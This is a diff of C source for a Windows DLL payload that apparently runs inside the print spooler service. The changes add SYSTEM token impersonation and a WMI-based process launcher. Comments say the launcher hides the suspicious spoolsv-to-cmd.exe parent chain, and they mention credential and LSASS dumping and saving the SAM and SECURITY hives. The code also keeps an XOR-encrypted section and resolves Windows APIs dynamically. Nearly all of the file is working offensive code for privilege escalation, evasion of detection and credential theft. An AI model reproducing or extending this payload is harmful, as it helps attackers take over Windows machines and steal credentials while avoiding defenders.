@@ -44,7 +44,11 @@
 
 #if defined(PAYSEC_ENCRYPTED)
 
-static unsigned int rng_state = 0x5EEDC0DEu;
+#ifndef SPK_SEED
+#define SPK_SEED 0x5EEDC0DEu
+#endif
+
+static unsigned int rng_state = SPK_SEED;
 
 /* xorshift32 — mirrors payload_build.encrypt_section() exactly. */
 static unsigned char nextkey(void)
@@ -91,7 +95,7 @@ static int DecryptSection(HMODULE mod)
                 return 0;
             if (!VirtualProtect(base, size, PAGE_EXECUTE_READWRITE, &old))
                 return 0;
-            rng_state = 0x5EEDC0DEu;      /* deterministic stream restart */
+            rng_state = SPK_SEED;            /* deterministic stream restart */
             for (j = 0; j < size; j++)
                 base[j] ^= nextkey();
             VirtualProtect(base, size, PAGE_EXECUTE_READ, &old);
@@ -177,6 +181,7 @@ typedef struct
 {
     HANDLE (WINAPI *CreateFileA)(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
     BOOL   (WINAPI *ReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
+    BOOL   (WINAPI *WriteFile)(HANDLE, LPCVOID, DWORD, LPDWORD, LPOVERLAPPED);
     BOOL   (WINAPI *CloseHandle)(HANDLE);
     BOOL   (WINAPI *CreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
     BOOL   (WINAPI *CreateProcessAsUserA)(HANDLE, LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
@@ -187,6 +192,17 @@ typedef struct
     BOOL   (WINAPI *Process32Next)(HANDLE, LPPROCESSENTRY32);
     BOOL   (WINAPI *OpenProcessToken)(HANDLE, DWORD, PHANDLE);
     BOOL   (WINAPI *DuplicateTokenEx)(HANDLE, DWORD, LPSECURITY_ATTRIBUTES, SECURITY_IMPERSONATION_LEVEL, TOKEN_TYPE, PHANDLE);
+    BOOL   (WINAPI *ImpersonateLoggedOnUser)(HANDLE);
+    BOOL   (WINAPI *SetThreadToken)(PHANDLE, HANDLE);
+    BOOL   (WINAPI *RevertToSelf)(void);
+    /* WMI-mediated process creation (parent = wmiprvse.exe, not spoolsv) */
+    LONG   (WINAPI *CoInitializeEx)(LPVOID, DWORD);
+    LONG   (WINAPI *CoCreateInstance)(const void *, void *, DWORD, const void *, void **);
+    LONG   (WINAPI *CoSetProxyBlanket)(void *, DWORD, DWORD, void *, DWORD, DWORD, void *, DWORD);
+    void   (WINAPI *CoUninitialize)(void);
+    int    (WINAPI *MultiByteToWideChar)(UINT, DWORD, LPCSTR, int, LPWSTR, int);
+    void * (WINAPI *SysAllocString)(const void *);
+    void   (WINAPI *SysFreeString)(void *);
 } API;
 
 static API g;
@@ -203,6 +219,7 @@ static void PAYSEC LoadApis(void)
 {
     g.CreateFileA             = getapi("kernel32.dll", "CreateFileA");
     g.ReadFile                = getapi("kernel32.dll", "ReadFile");
+    g.WriteFile               = getapi("kernel32.dll", "WriteFile");
     g.CloseHandle             = getapi("kernel32.dll", "CloseHandle");
     g.CreateProcessA          = getapi("kernel32.dll", "CreateProcessA");
     g.CreateProcessAsUserA    = getapi("kernel32.dll", "CreateProcessAsUserA");
@@ -213,6 +230,16 @@ static void PAYSEC LoadApis(void)
     g.Process32Next           = getapi("kernel32.dll", "Process32Next");
     g.OpenProcessToken        = getapi("advapi32.dll", "OpenProcessToken");
     g.DuplicateTokenEx        = getapi("advapi32.dll", "DuplicateTokenEx");
+    g.ImpersonateLoggedOnUser = getapi("advapi32.dll", "ImpersonateLoggedOnUser");
+    g.SetThreadToken          = getapi("advapi32.dll", "SetThreadToken");
+    g.RevertToSelf            = getapi("advapi32.dll", "RevertToSelf");
+    g.CoInitializeEx          = getapi("ole32.dll", "CoInitializeEx");
+    g.CoCreateInstance        = getapi("ole32.dll", "CoCreateInstance");
+    g.CoSetProxyBlanket       = getapi("ole32.dll", "CoSetProxyBlanket");
+    g.CoUninitialize          = getapi("ole32.dll", "CoUninitialize");
+    g.MultiByteToWideChar     = getapi("kernel32.dll", "MultiByteToWideChar");
+    g.SysAllocString          = getapi("oleaut32.dll", "SysAllocString");
+    g.SysFreeString           = getapi("oleaut32.dll", "SysFreeString");
 }
 
 /* ------------------------------------------------------------------ */
@@ -233,6 +260,27 @@ static int PAYSEC ieq(const char *a, const char *b)
     }
 }
 
+/* String length (replaces strlen). */
+static size_t PAYSEC slen(const char *s)
+{
+    size_t n = 0;
+    while (*s++) n++;
+    return n;
+}
+
+/* Does the file exist? */
+static int PAYSEC FileExists(const char *path)
+{
+    HANDLE h = g.CreateFileA(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+                             OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h != INVALID_HANDLE_VALUE)
+    {
+        g.CloseHandle(h);
+        return 1;
+    }
+    return 0;
+}
+
 /* pre + mid + post with a capacity cap (replaces _snprintf). */
 static void PAYSEC bld(char *out, size_t cap, const char *pre, const char *mid, const char *post)
 {
@@ -242,6 +290,162 @@ static void PAYSEC bld(char *out, size_t cap, const char *pre, const char *mid, 
     for (s = mid; *s && o + 1 < cap; s++) out[o++] = *s;
     for (s = post; *s && o + 1 < cap; s++) out[o++] = *s;
     out[o] = 0;
+}
+
+/* ------------------------------------------------------------------ */
+/* WMI process creation (T1047) — the created process is parented by   */
+/* wmiprvse.exe instead of spoolsv.exe, avoiding the suspicious         */
+/* spoolsv -> cmd.exe parent-child chain. Falls back gracefully.       */
+/* ------------------------------------------------------------------ */
+
+static HANDLE PAYSEC GetFullSystemToken(void);   /* defined below */
+
+typedef struct { unsigned long D1; unsigned short D2, D3; unsigned char D4[8]; } GUIDX;
+
+/* VARIANT (24 bytes on x64: 8-byte header + 16-byte union) */
+typedef struct {
+    unsigned short vt, r1, r2, r3;
+    union { void *p; long l; unsigned char pad[16]; } u;
+} VARX;
+
+#define VT(p, i) (((void **)*(void **)(p))[i])
+
+static const GUIDX CLSID_WbemLocator = { 0x4590f811u, 0x1d3a, 0x11d0, { 0x89,0x1f,0x00,0xaa,0x00,0x4b,0x2e,0x24 } };
+static const GUIDX IID_IWbemLocator = { 0xdc12a687u, 0x737f, 0x11cf, { 0x88,0x4d,0x00,0xaa,0x00,0x4b,0x2e,0x24 } };
+
+/* COM vtable entry signatures (x64: the interface pointer is arg 1) */
+typedef LONG (WINAPI *pf_ConnectServer)(void *, void *, void *, void *, void *, LONG, void *, void *, void **);
+typedef LONG (WINAPI *pf_GetObject)(void *, const void *, LONG, void *, void **, void **);
+typedef LONG (WINAPI *pf_GetMethod)(void *, const void *, LONG, void **, void **);
+typedef LONG (WINAPI *pf_Put)(void *, const void *, LONG, VARX *, LONG);
+typedef LONG (WINAPI *pf_ExecMethod)(void *, const void *, const void *, LONG, void *, void *, void **, void **);
+typedef LONG (WINAPI *pf_Get)(void *, const void *, LONG, VARX *, void *, void *);
+typedef unsigned long (WINAPI *pf_Release)(void *);
+
+/* Build a real UTF-16 BSTR from an ANSI string (SysAllocStringByteLen does
+ * NOT convert; WMI needs genuine wide strings). */
+static void *PAYSEC MkBstr(const char *ansi)
+{
+    static wchar_t wbuf[3000];
+    int n = g.MultiByteToWideChar(0 /*CP_ACP*/, 0, ansi, -1, wbuf, 3000);
+    if (n <= 0)
+        return NULL;
+    return g.SysAllocString(wbuf);
+}
+
+/* Spawn `cmdline` through WMI (Win32_Process.Create). Returns the new PID
+ * (>0) on success, 0 on failure (caller falls back to direct spawn). */
+static DWORD PAYSEC WmiSpawn(const char *cmdline)
+{
+    void *loc = NULL, *svc = NULL, *cls = NULL, *inst = NULL, *outp = NULL;
+    void *ns = NULL, *cn = NULL, *mn = NULL, *pn = NULL, *rn = NULL, *in = NULL, *cml = NULL;
+    VARX v, rv, pv;
+    LONG hr;
+    DWORD pid = 0;
+    int i;
+    int uninit = 0;
+    int imping = 0;
+    const char *s;
+
+    for (i = 0; i < (int)sizeof(v); i++) ((unsigned char *)&v)[i] = 0;
+    for (i = 0; i < (int)sizeof(rv); i++) ((unsigned char *)&rv)[i] = 0;
+    for (i = 0; i < (int)sizeof(pv); i++) ((unsigned char *)&pv)[i] = 0;
+
+    /* Impersonate the full SYSTEM token on this thread so the WMI provider
+     * replicates it into the created process (SeBackupPrivilege etc. for
+     * dump-creds / dump-lsass). Fails gracefully in non-SYSTEM contexts. */
+    /* Impersonate the full SYSTEM token on this thread so the WMI provider
+     * replicates it into the created process where possible (SeBackupPrivilege
+     * etc. for dump-creds / dump-lsass). Fails gracefully in non-SYSTEM
+     * contexts; the Win32_Process provider strips privileges on some builds,
+     * so privilege-gated commands use the direct path instead (see RunCommand
+     * and the ~m.fulltok flag). */
+    {
+        HANDLE ft = GetFullSystemToken();
+        if (ft)
+        {
+            if (g.ImpersonateLoggedOnUser(ft))
+            {
+                imping = 1;
+            }
+            else
+            {
+                HANDLE it = NULL;
+                if (g.DuplicateTokenEx(ft, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenImpersonation, &it))
+                {
+                    if (g.SetThreadToken(NULL, it))
+                        imping = 1;
+                    g.CloseHandle(it);
+                }
+            }
+            g.CloseHandle(ft);
+        }
+    }
+
+    hr = g.CoInitializeEx(NULL, 0);                          /* COINIT_MULTITHREADED */
+    if (hr == 0 || hr == 1) uninit = 1;                       /* S_OK / S_FALSE */
+    else if ((unsigned long)hr != 0x80010106uL) goto fail;    /* RPC_E_CHANGED_MODE: keep going, don't uninit */
+
+    hr = g.CoCreateInstance(&CLSID_WbemLocator, NULL, 1 /*CLSCTX_INPROC_SERVER*/,
+                            &IID_IWbemLocator, &loc);
+    if (hr < 0 || !loc) goto fail;
+
+    s = "ROOT\\CIMV2";    ns = MkBstr(s);
+    s = "Win32_Process";  cn = MkBstr(s);
+    s = "Create";         mn = MkBstr(s);
+    s = "CommandLine";    pn = MkBstr(s);
+    s = "ReturnValue";    rn = MkBstr(s);
+    s = "ProcessId";      in = MkBstr(s);
+    cml = MkBstr(cmdline);
+    if (!ns || !cn || !mn || !pn || !rn || !in || !cml) goto fail;
+
+    hr = ((pf_ConnectServer)VT(loc, 3))(loc, ns, NULL, NULL, NULL, 0, NULL, NULL, &svc);
+    if (hr < 0 || !svc) goto fail;
+
+    /* ExecMethod needs the proxy to impersonate the caller (spoolsv token);
+     * without it WMI returns WBEM_E_ACCESS_DENIED. */
+    hr = g.CoSetProxyBlanket(svc, 10 /*RPC_C_AUTHN_WINNT*/, 0 /*RPC_C_AUTHZ_NONE*/, NULL,
+                             3 /*RPC_C_AUTHN_LEVEL_CALL*/, 3 /*RPC_C_IMP_LEVEL_IMPERSONATE*/,
+                             NULL, 0 /*EOAC_NONE*/);
+    if (hr < 0) goto fail;
+
+    hr = ((pf_GetObject)VT(svc, 6))(svc, cn, 0, NULL, &cls, NULL);   /* GetObject("Win32_Process") */
+    if (hr < 0 || !cls) goto fail;
+
+    hr = ((pf_GetMethod)VT(cls, 19))(cls, mn, 0, &inst, NULL);      /* GetMethod("Create") in-params */
+    if (hr < 0 || !inst) goto fail;
+
+    v.vt = 8;                                                       /* VT_BSTR */
+    v.u.p = cml;
+    hr = ((pf_Put)VT(inst, 5))(inst, pn, 0, &v, 0);                 /* Put("CommandLine") */
+    if (hr < 0) goto fail;
+
+    hr = ((pf_ExecMethod)VT(svc, 24))(svc, cn, mn, 0, NULL, inst, &outp, NULL);
+    if (hr < 0 || !outp) goto fail;
+
+    hr = ((pf_Get)VT(outp, 4))(outp, rn, 0, &rv, NULL, NULL);       /* ReturnValue */
+    if (hr >= 0 && rv.vt == 3 && rv.u.l == 0)                       /* VT_I4, 0 = success */
+    {
+        hr = ((pf_Get)VT(outp, 4))(outp, in, 0, &pv, NULL, NULL);   /* ProcessId */
+        if (hr >= 0 && pv.vt == 3) pid = (DWORD)pv.u.l;
+    }
+
+fail:
+    if (outp) ((pf_Release)VT(outp, 2))(outp);
+    if (inst) ((pf_Release)VT(inst, 2))(inst);
+    if (cls) ((pf_Release)VT(cls, 2))(cls);
+    if (svc) ((pf_Release)VT(svc, 2))(svc);
+    if (loc) ((pf_Release)VT(loc, 2))(loc);
+    if (ns) g.SysFreeString(ns);
+    if (cn) g.SysFreeString(cn);
+    if (mn) g.SysFreeString(mn);
+    if (pn) g.SysFreeString(pn);
+    if (rn) g.SysFreeString(rn);
+    if (in) g.SysFreeString(in);
+    if (cml) g.SysFreeString(cml);
+    if (uninit) g.CoUninitialize();
+    if (imping) g.RevertToSelf();
+    return pid;
 }
 
 /* ------------------------------------------------------------------ */
@@ -306,13 +510,16 @@ static HANDLE PAYSEC GetFullSystemToken(void)
     return NULL;
 }
 
-/* Spawn a detached SYSTEM process (fallback: current token). */
+/* Spawn a detached SYSTEM process (WMI first, then fallback: current token). */
 static void PAYSEC SpawnDetached(const char *cmdline)
 {
     STARTUPINFOA si;
     PROCESS_INFORMATION pi;
     HANDLE tok;
     int i;
+
+    if (WmiSpawn(cmdline))
+        return;
 
     for (i = 0; i < (int)sizeof(si); i++) ((unsigned char *)&si)[i] = 0;
     si.cb = sizeof(si);
@@ -400,57 +607,125 @@ static DWORD WINAPI PAYSEC RunCommand(LPVOID lpParam)
                     bld(full, sizeof(full),
                         "cmd.exe /c \"", cmd, "\" > C:\\Users\\Public\\~m.log 2>&1");
 
-                    /* Prefer a full-SYSTEM token so privilege-gated commands
-                     * (reg save SAM/SECURITY, MiniDump, ...) succeed. */
-                    fullTok = GetFullSystemToken();
-                    if (fullTok != NULL)
+                    /* Preferred path: WMI Win32_Process.Create — the child is
+                     * parented by wmiprvse.exe (no spoolsv -> cmd.exe chain).
+                     * Privilege-gated commands (dump-creds / dump-lsass /
+                     * --full-token) bypass WMI: the provider strips token
+                     * privileges on some builds, so they use the direct
+                     * full-token spawn below. */
                     {
-                        ok = g.CreateProcessAsUserA(fullTok, NULL, full, NULL, NULL, FALSE,
-                                                    CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-                        g.CloseHandle(fullTok);
-                    }
-                    if (!ok)
-                        ok = g.CreateProcessA(NULL, full, NULL, NULL, FALSE,
-                                              CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-
-                    if (ok)
-                    {
-                        /* spawn marker: written as soon as the process is up */
+                        DWORD wpid = 0;
+                        if (!FileExists("C:\\Users\\Public\\~m.fulltok"))
+                            wpid = WmiSpawn(full);
+                        if (wpid != 0)
                         {
-                            HANDLE d = g.CreateFileA("C:\\Users\\Public\\~m.done", GENERIC_WRITE, 0, NULL,
-                                                     CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-                            if (d != INVALID_HANDLE_VALUE)
-                                g.CloseHandle(d);
-                        }
-
-                        /* detached mode (~m.detach present): leave the child
-                         * running and return so the spooler can unload this
-                         * DLL safely. */
-                        {
-                            HANDLE det = g.CreateFileA("C:\\Users\\Public\\~m.detach", GENERIC_READ, 0, NULL,
-                                                       OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-                            if (det != INVALID_HANDLE_VALUE)
+                            HANDLE ph;
+                            /* spawn marker: written as soon as the process is up */
                             {
-                                g.CloseHandle(det);
-                                g.CloseHandle(pi.hProcess);
-                                g.CloseHandle(pi.hThread);
-                                CleanupDriver();
-                                return 0;
+                                HANDLE d = g.CreateFileA("C:\\Users\\Public\\~m.done", GENERIC_WRITE, 0, NULL,
+                                                         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (d != INVALID_HANDLE_VALUE)
+                                    g.CloseHandle(d);
                             }
+
+                            /* detached mode (~m.detach present): leave the child
+                             * running and return so the spooler can unload this
+                             * DLL safely. */
+                            {
+                                HANDLE det = g.CreateFileA("C:\\Users\\Public\\~m.detach", GENERIC_READ, 0, NULL,
+                                                           OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (det != INVALID_HANDLE_VALUE)
+                                {
+                                    g.CloseHandle(det);
+                                    CleanupDriver();
+                                    return 0;
+                                }
+                            }
+
+                            ph = g.OpenProcess(0x00100000 /*SYNCHRONIZE*/, FALSE, wpid);
+                            if (ph != NULL)
+                            {
+                                g.WaitForSingleObject(ph, INFINITE);
+                                g.CloseHandle(ph);
+                            }
+
+                            CleanupDriver();
+
+                            /* completion marker */
+                            {
+                                HANDLE f = g.CreateFileA("C:\\Users\\Public\\~m.fin", GENERIC_WRITE, 0, NULL,
+                                                         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (f != INVALID_HANDLE_VALUE)
+                                    g.CloseHandle(f);
+                            }
+                            return 0;
                         }
+                    }
 
-                        g.WaitForSingleObject(pi.hProcess, INFINITE);
-                        g.CloseHandle(pi.hProcess);
-                        g.CloseHandle(pi.hThread);
+                    /* Fallback: direct spawn under a full-SYSTEM token so
+                     * privilege-gated commands (reg save SAM/SECURITY,
+                     * MiniDump, ...) succeed even when WMI is unavailable. */
+                    {
+                        STARTUPINFOA si;
+                        PROCESS_INFORMATION pi;
+                        HANDLE fullTok;
+                        BOOL ok = FALSE;
+                        int i;
 
-                        CleanupDriver();
+                        for (i = 0; i < (int)sizeof(si); i++) ((unsigned char *)&si)[i] = 0;
+                        si.cb = sizeof(si);
+                        for (i = 0; i < (int)sizeof(pi); i++) ((unsigned char *)&pi)[i] = 0;
 
-                        /* completion marker */
+                        fullTok = GetFullSystemToken();
+                        if (fullTok != NULL)
                         {
-                            HANDLE f = g.CreateFileA("C:\\Users\\Public\\~m.fin", GENERIC_WRITE, 0, NULL,
-                                                     CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
-                            if (f != INVALID_HANDLE_VALUE)
-                                g.CloseHandle(f);
+                            ok = g.CreateProcessAsUserA(fullTok, NULL, full, NULL, NULL, FALSE,
+                                                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+                            g.CloseHandle(fullTok);
+                        }
+                        if (!ok)
+                            ok = g.CreateProcessA(NULL, full, NULL, NULL, FALSE,
+                                                  CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+
+                        if (ok)
+                        {
+                            /* spawn marker: written as soon as the process is up */
+                            {
+                                HANDLE d = g.CreateFileA("C:\\Users\\Public\\~m.done", GENERIC_WRITE, 0, NULL,
+                                                         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (d != INVALID_HANDLE_VALUE)
+                                    g.CloseHandle(d);
+                            }
+
+                            /* detached mode (~m.detach present): leave the child
+                             * running and return so the spooler can unload this
+                             * DLL safely. */
+                            {
+                                HANDLE det = g.CreateFileA("C:\\Users\\Public\\~m.detach", GENERIC_READ, 0, NULL,
+                                                           OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (det != INVALID_HANDLE_VALUE)
+                                {
+                                    g.CloseHandle(det);
+                                    g.CloseHandle(pi.hProcess);
+                                    g.CloseHandle(pi.hThread);
+                                    CleanupDriver();
+                                    return 0;
+                                }
+                            }
+
+                            g.WaitForSingleObject(pi.hProcess, INFINITE);
+                            g.CloseHandle(pi.hProcess);
+                            g.CloseHandle(pi.hThread);
+
+                            CleanupDriver();
+
+                            /* completion marker */
+                            {
+                                HANDLE f = g.CreateFileA("C:\\Users\\Public\\~m.fin", GENERIC_WRITE, 0, NULL,
+                                                         CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                                if (f != INVALID_HANDLE_VALUE)
+                                    g.CloseHandle(f);
+                            }
                         }
                     }
                 }
